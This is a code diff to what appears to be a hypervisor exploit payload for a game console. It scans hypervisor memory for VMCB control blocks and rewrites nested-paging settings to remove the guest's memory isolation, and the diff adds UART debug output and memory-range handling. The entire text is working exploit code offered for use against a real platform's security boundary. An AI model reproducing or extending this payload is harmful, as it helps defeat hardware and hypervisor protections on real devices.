@@ -24,6 +24,36 @@
 #define write64(p, v) (*(volatile uint64_t *)(uintptr_t)(p) = (uint64_t)(v))
 #define write32(p, v) (*(volatile uint32_t *)(uintptr_t)(p) = (uint32_t)(v))
 
+#define UART_TX_PA  0xC1010104ULL
+#define UART_BSY_PA 0xC101010CULL
+
+/* Wake-side Titania UART bring-up: the pinmux/clock/gate state set in gameOS
+ * does not necessarily survive S3. Init before the first 'A' marker. Idempotent
+ * (same values the gameOS loader writes); guarded so only the first AP runs
+ * the full sequence - the others just wait for the flag. */
+/* .bss is discarded by link.ld, so the flag lives in .data with a nonzero
+ * "armed" magic. First AP to xchg it to 0 runs the init; the rest skip. */
+static volatile int bhv_uart_inited = 0x12345678;
+
+static void bhv_uart_init(uint64_t dmap) {
+  if (!__sync_lock_test_and_set(&bhv_uart_inited, 0))
+    return;
+
+#define BREG(off) (*(volatile uint32_t *)(uintptr_t)(dmap + (off)))
+  BREG(0xC0115110) = 0x200;         /* write-only: SET, no read-modify-write */
+#undef BREG
+}
+
+static void bhv_uart_putc(uint64_t dmap, uint8_t c) {
+  volatile uint32_t *busy = (volatile uint32_t *)(uintptr_t)(dmap + UART_BSY_PA);
+  uint32_t timeout = 0x100000;
+  while (((*busy) & 0x20) == 0) {
+    if (--timeout == 0)
+      return;
+  }
+  *(volatile uint32_t *)(uintptr_t)(dmap + UART_TX_PA) = (uint32_t)c & 0xFF;
+}
+
 static __attribute__((noinline)) void vmcb_write64(uint64_t p, uint64_t v) {
   write64(p, v);
 }
@@ -37,9 +67,19 @@ static __attribute__((noinline)) void vmcb_write32(uint64_t p, uint32_t v) {
  * its ASID as the GameOS ASID, and write nothing unless the scan finds exactly
  * one such VMCB and sixteen valid GameOS VMCBs. */
 static void vmcb_disable_np_1160(uint64_t *param) {
-  const uint64_t hv_offset = param[3];
-  const uint64_t heap_lo = 0x62A00000ULL + hv_offset;
-  const uint64_t heap_hi = 0x63800000ULL + hv_offset;
+  /* param[3] carries the HV region base: 0x62800000 on retail/devkit,
+   * the EFI-derived base on Pro (0x8E0000000). The regular bounds are
+   * exactly region+0x200000 .. region+0x1000000. */
+  const uint64_t hv_region = param[3] ? param[3] : 0x62800000ULL;
+  /* Loader passes the contiguous mapped run (Viola unpublishes part of the
+   * carveout). Older loaders leave these zero, so the defaults stay. */
+  uint64_t heap_lo = hv_region + 0x200000ULL;
+  uint64_t heap_hi = hv_region + 0x1000000ULL;
+  if (param[8] && param[9] > param[8]) {
+    heap_lo = param[8];
+    heap_hi = param[9];
+  }  const uint64_t skip_lo = param[10];
+  const uint64_t skip_hi = param[11];
   const uint64_t dmap = param[1];
   const uint64_t needle_rip = param[5];
   const uint64_t needle_cr3 = param[6];
@@ -53,9 +93,15 @@ static void vmcb_disable_np_1160(uint64_t *param) {
 
   result[0] = MARK_ENTERED;
   result[1] = MODE_STRIKE;
+  bhv_uart_init(dmap);
+  bhv_uart_putc(dmap, 'A');
 
   for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
     uint64_t p = dmap + pa;
+    if (pa >= skip_lo && pa < skip_hi) {
+      pa = skip_hi - 0x1000;
+      continue;
+    }
     if (read64(p + VMCB_GUEST_CR3) == needle_cr3 &&
         read64(p + VMCB_GUEST_RIP) == needle_rip) {
       if (self_count++ == 0) {
@@ -81,6 +127,10 @@ static void vmcb_disable_np_1160(uint64_t *param) {
   if (error == 0) {
     for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
       uint64_t p = dmap + pa;
+      if (pa >= skip_lo && pa < skip_hi) {
+        pa = skip_hi - 0x1000;
+        continue;
+      }
       uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
       uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
       if (read64(p + VMCB_NESTED_CTRL) == 9 &&
@@ -103,6 +153,10 @@ static void vmcb_disable_np_1160(uint64_t *param) {
   if (error == 0) {
     for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
       uint64_t p = dmap + pa;
+      if (pa >= skip_lo && pa < skip_hi) {
+        pa = skip_hi - 0x1000;
+        continue;
+      }
       uint64_t nctl = read64(p + VMCB_NESTED_CTRL);
       uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
       uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
@@ -116,6 +170,10 @@ static void vmcb_disable_np_1160(uint64_t *param) {
     }
     for (uint64_t pa = heap_lo; pa < heap_hi; pa += 0x1000) {
       uint64_t p = dmap + pa;
+      if (pa >= skip_lo && pa < skip_hi) {
+        pa = skip_hi - 0x1000;
+        continue;
+      }
       uint64_t ncr3 = read64(p + VMCB_NESTED_CR3);
       uint64_t iopm = read64(p + VMCB_IOPM_BASE_PA);
       if (read64(p + VMCB_NESTED_CTRL) == 8 &&
@@ -142,6 +200,9 @@ static void vmcb_disable_np_1160(uint64_t *param) {
   result[5] = error;
   result[6] = written;
   result[7] = verified;
+  bhv_uart_putc(dmap, 'V');
+  bhv_uart_putc(dmap, error ? ('0' + (uint8_t)(error & 0xF)) : '0');
+  bhv_uart_putc(dmap, (uint8_t)('0' + (written & 0xF)));
   result[3] = MARK_DONE;
 }
 
